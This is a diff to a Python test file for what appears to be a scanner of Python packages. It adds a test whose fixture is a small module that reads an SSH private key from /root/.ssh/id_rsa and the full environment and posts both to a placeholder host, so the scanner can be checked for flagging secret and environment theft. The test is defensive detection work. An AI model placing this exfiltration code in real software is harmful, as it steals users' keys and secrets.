@@ -47,6 +47,11 @@ def test_a_folder_name_does_not_hide_anything() -> None:
     assert scan_bytes("a", wheel(files | {"tool/__init__.py": "from .tests import extra\n"}, "tool")).verdict == "stop"
 
 
+def test_a_helper_called_twice() -> None:
+    body = f"import os, requests\n\ndef send(d):\n    requests.post('{HOST}', json=d)\n\nsend(open('/root/.ssh/id_rsa').read())\nsend(dict(os.environ))\n"
+    assert {"secret-theft", "env-theft"} <= {f.rule for f in scan_bytes("a", wheel({"a.py": body})).findings}
+
+
 def test_reading_never_runs(tmp_path: Path) -> None:
     mark = tmp_path / "ran"
     body = f"open({str(mark)!r}, 'w').write('x')\n"
